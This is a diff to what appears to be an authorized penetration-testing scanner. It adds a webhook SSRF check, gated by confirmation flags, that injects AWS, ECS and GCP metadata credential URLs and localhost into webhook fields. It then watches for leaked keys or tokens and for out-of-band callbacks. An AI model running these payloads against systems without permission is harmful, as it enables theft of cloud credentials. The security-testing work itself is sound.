@@ -502,10 +502,103 @@ def test_blind_ssrf(base_url: str, params: List[str], oob_domain: str,
 # Main runner
 # ─────────────────────────────────────────────────────────
 
+WEBHOOK_TARGETS = [
+    ("aws metadata", "http://169.254.169.254/latest/meta-data/iam/security-credentials/"),
+    ("ecs metadata", "http://169.254.170.2/v2/credentials"),
+    ("gcp token", "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"),
+    ("localhost", "http://127.0.0.1:8080/"),
+]
+
+
+def _set_path(obj, path, value):
+    parts = str(path or "url").split(".")
+    cur = obj
+    for part in parts[:-1]:
+        cur = cur.setdefault(part, {})
+    cur[parts[-1]] = value
+
+
+def _webhook_leak(body):
+    lowered = (body or "").lower()
+    if '"access_token"' in lowered and '"expires_in"' in lowered:
+        return True
+    indicators = (
+        '"accesskeyid"', '"secretaccesskey"', '"azenvironment"',
+        '"vmid"', '"etcdserver"',
+    )
+    return any(marker in lowered for marker in indicators)
+
+
+def test_webhook_ssrf(base_url, session, cfg, oob=None, oob_domain=None,
+                      allow_state_change=False):
+    """Send URL-bearing webhook fields and confirm server-side fetch."""
+    if cfg.get("confirm") is not True:
+        print("[REFUSE] ssrf webhook: confirm is not true", flush=True)
+        return []
+    if cfg.get("allow_state_change") is not True or not allow_state_change:
+        print("[SKIP] ssrf webhook: needs allow_state_change in config and mission",
+              flush=True)
+        return []
+    specs = cfg.get("requests") or cfg.get("endpoints") or []
+    if not specs:
+        print("[SKIP] ssrf webhook: no requests", flush=True)
+        return []
+
+    targets = []
+    if oob is not None:
+        token = oob.token("webhook")
+        targets.append((f"oob:{token}", oob.url(token), token))
+    elif oob_domain:
+        targets.append(("oob-domain", f"http://{oob_domain}/webhook", None))
+    targets.extend((label, url, None) for label, url in WEBHOOK_TARGETS)
+
+    for spec in specs:
+        method = str(spec.get("method") or "POST").upper()
+        if method not in ("POST", "PUT", "PATCH") and not allow_state_change:
+            continue
+        path = str(spec.get("path") or "/")
+        url = path if path.startswith(("http://", "https://")) else urljoin(base_url, path)
+        field = spec.get("field") or "url"
+        headers = spec.get("headers") or {}
+        for label, payload, token in targets:
+            body = json.loads(json.dumps(spec.get("body") or {}))
+            _set_path(body, field, payload)
+            try:
+                response = session.request(method, url, json=body,
+                                           headers=headers, timeout=15,
+                                           verify=False, allow_redirects=False)
+            except Exception:
+                continue
+            text = response.text or ""
+            if _webhook_leak(text):
+                finding("CRITICAL", f"Webhook SSRF response leak via {field}", url,
+                        f"{label} returned metadata content", text[:400])
+                return FINDINGS
+            if oob is not None and token is not None:
+                hit = oob.wait(token, timeout=10)
+                if hit:
+                    finding("CRITICAL", f"Webhook SSRF confirmed via OOB ({label})",
+                            url, f"field={field} payload={payload}",
+                            json.dumps(hit)[:400])
+                    return FINDINGS
+            print(f"   [>] webhook {field}={label} -> HTTP {response.status_code}")
+    return FINDINGS
+
+
 def run(targets: List[str], oob_domain: str = None, oob=None,
-        module_timeout: int = 120, allow_state_change: bool = False):
+        module_timeout: int = 120, allow_state_change: bool = False,
+        webhook=None):
     session = requests.Session()
     session.headers.update({"User-Agent": "Mozilla/5.0 (Pentest; RedTeam/1.0)"})
+    webhook_cfg = {}
+    if isinstance(webhook, dict):
+        webhook_cfg = webhook
+    elif isinstance(webhook, str) and webhook:
+        try:
+            with open(webhook) as fh:
+                webhook_cfg = json.load(fh)
+        except Exception as exc:  # noqa: BLE001
+            print(f"[ERROR] ssrf webhook config: {exc}", flush=True)
 
     per_target = max(25.0, (float(module_timeout) * 0.8) / max(1, len(targets)))
     for target in targets:
@@ -549,6 +642,10 @@ def run(targets: List[str], oob_domain: str = None, oob=None,
                            allow_state_change=allow_state_change)
         if oob_domain:
             test_blind_ssrf(target, live, oob_domain, session, oob=oob)
+        if webhook_cfg:
+            test_webhook_ssrf(target, session, webhook_cfg, oob=oob,
+                              oob_domain=oob_domain,
+                              allow_state_change=allow_state_change)
 
     return FINDINGS
 
